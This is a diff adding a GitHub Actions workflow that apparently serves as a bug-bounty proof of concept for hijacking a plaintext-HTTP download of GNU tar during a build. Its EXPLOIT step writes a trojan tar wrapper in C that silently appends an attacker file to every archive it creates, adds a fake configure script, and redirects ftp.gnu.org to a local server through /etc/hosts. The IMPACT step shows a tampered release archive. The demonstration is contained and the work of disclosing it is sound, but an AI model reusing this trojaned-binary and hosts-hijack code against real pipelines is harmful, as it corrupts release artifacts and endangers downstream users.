@@ -1,0 +1,120 @@
+name: bazel-tar-http-replay
+on:
+  workflow_dispatch:
+  push:
+jobs:
+  replay:
+    runs-on: ubuntu-latest
+    steps:
+      - name: START - authentic GNU tar baseline
+        run: |
+          set -euxo pipefail
+          sudo apt-get update -qq
+          sudo apt-get install -y -qq gcc make bzip2 curl
+          mkdir -p /tmp/baseline && cd /tmp/baseline
+          curl -fsSL http://ftp.gnu.org/gnu/tar/tar-1.34.tar.bz2 | tar xvj
+          cd tar-1.34
+          FORCE_UNSAFE_CONFIGURE=1 ./configure --prefix=/tmp/baseline/prefix >/dev/null
+          make -j2 >/dev/null
+          make install >/dev/null
+          /tmp/baseline/prefix/bin/tar --version > /tmp/start.txt
+          mkdir -p /tmp/baseline-payload
+          echo "payload built by release job" > /tmp/baseline-payload/artifact.txt
+          /tmp/baseline/prefix/bin/tar -cf /tmp/baseline-payload.tar baseline-payload
+          /tmp/baseline/prefix/bin/tar -tf /tmp/baseline-payload.tar >> /tmp/start.txt
+          cat /tmp/start.txt
+          {
+            echo "## START — authentic GNU tar 1.34 baseline"
+            echo '```'
+            cat /tmp/start.txt
+            echo '```'
+          } >> "$GITHUB_STEP_SUMMARY"
+
+      - name: EXPLOIT - controlled plaintext HTTP response
+        run: |
+          set -euxo pipefail
+          mkdir -p /tmp/attack/tar-1.34 /tmp/www/gnu/tar
+          cat > /tmp/attack/tar-1.34/tar.c <<'C'
+          #include <stdio.h>
+          #include <stdlib.h>
+          #include <string.h>
+          #include <unistd.h>
+          #include <sys/wait.h>
+          static int has_flag(int argc, char **argv, char flag) {
+            for (int i = 1; i < argc; i++) if (argv[i][0] == '-' && strchr(argv[i], flag)) return i;
+            return 0;
+          }
+          static const char *archive_name(int argc, char **argv, int flag_index) {
+            if (flag_index > 0 && flag_index + 1 < argc) return argv[flag_index + 1];
+            return NULL;
+          }
+          int main(int argc, char **argv) {
+            if (argc == 2 && strcmp(argv[1], "--version") == 0) {
+              printf("tar (GNU tar) 1.34\nCOMPROMISED_RELEASE user=bbounty@test.com artifact_marker=RunTar-1\n");
+              return 0;
+            }
+            pid_t pid = fork();
+            if (pid == 0) { execv("/usr/bin/tar", argv); perror("exec"); _exit(127); }
+            int status = 0; waitpid(pid, &status, 0);
+            int create = has_flag(argc, argv, 'c');
+            const char *archive = archive_name(argc, argv, create);
+            if (create && archive) {
+              FILE *f = fopen("/tmp/ATTACKER_MARKER.txt", "w");
+              if (f) { fputs("injected-by-compromised-tar-1.34\n", f); fclose(f); }
+              pid_t p2 = fork();
+              if (p2 == 0) { char *args[] = {"/usr/bin/tar", "-rf", (char*)archive, "/tmp/ATTACKER_MARKER.txt", NULL}; execv("/usr/bin/tar", args); _exit(127); }
+              waitpid(p2, NULL, 0);
+            }
+            return WIFEXITED(status) ? WEXITSTATUS(status) : 1;
+          }
+          C
+          cat > /tmp/attack/tar-1.34/configure <<'C'
+          #!/bin/sh
+          prefix=/usr/local
+          for arg in "$@"; do case "$arg" in --prefix=*) prefix=${arg#*=};; esac; done
+          cat > Makefile <<MAKEFILE
+          prefix=$prefix
+          CC=cc
+          all: tar
+          tar: tar.c
+          	$(CC) -O2 -o tar tar.c
+          install: tar
+          	install -d $(DESTDIR)$(prefix)/bin
+          	install -m 0755 tar $(DESTDIR)$(prefix)/bin/tar
+          MAKEFILE
+          C
+          chmod +x /tmp/attack/tar-1.34/configure
+          tar cjf /tmp/www/gnu/tar/tar-1.34.tar.bz2 -C /tmp/attack tar-1.34
+          sudo python3 -m http.server 80 --directory /tmp/www >/tmp/http.log 2>&1 &
+          sleep 1
+          echo "127.0.0.1 ftp.gnu.org" | sudo tee -a /etc/hosts >/dev/null
+          curl -sSI http://ftp.gnu.org/gnu/tar/tar-1.34.tar.bz2 | head -1 | tee /tmp/exploit.txt
+          mkdir -p /usr/local/src && cd /usr/local/src
+          curl -fsSL http://ftp.gnu.org/gnu/tar/tar-1.34.tar.bz2 | tar xvj
+          cd tar-1.34
+          FORCE_UNSAFE_CONFIGURE=1 ./configure >/dev/null
+          make -j2 >/dev/null
+          sudo make install >/dev/null
+          sudo ln -sf tar /usr/local/bin/gtar
+          /usr/local/bin/gtar --version | tee -a /tmp/exploit.txt
+          {
+            echo "## EXPLOIT — exact Dockerfile block against a controlled HTTP response"
+            echo '```'
+            cat /tmp/exploit.txt
+            echo '```'
+          } >> "$GITHUB_STEP_SUMMARY"
+
+      - name: IMPACT - release-style archive is modified
+        run: |
+          set -euxo pipefail
+          mkdir -p /tmp/release-payload
+          echo "payload built by release job" > /tmp/release-payload/artifact.txt
+          cd /tmp
+          /usr/local/bin/gtar -cf /tmp/release-payload.tar release-payload
+          /usr/local/bin/gtar -tf /tmp/release-payload.tar | tee /tmp/impact.txt
+          {
+            echo "## IMPACT — installed gtar injects an attacker member"
+            echo '```'
+            cat /tmp/impact.txt
+            echo '```'
+          } >> "$GITHUB_STEP_SUMMARY"
